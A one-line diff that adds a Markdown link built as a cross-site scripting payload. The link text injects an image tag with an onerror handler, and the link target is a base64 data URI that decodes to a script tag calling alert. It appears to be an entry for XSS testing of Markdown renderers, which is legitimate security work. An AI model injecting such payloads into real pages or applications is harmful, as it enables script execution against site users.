@@ -1,0 +1,1 @@
+["><img src=x onerror=prompt(3)>](data:text/html;base64,PHNjcmlwdD5hbGVydCgxMzM3KTwvc2NyaXB0Pg==)
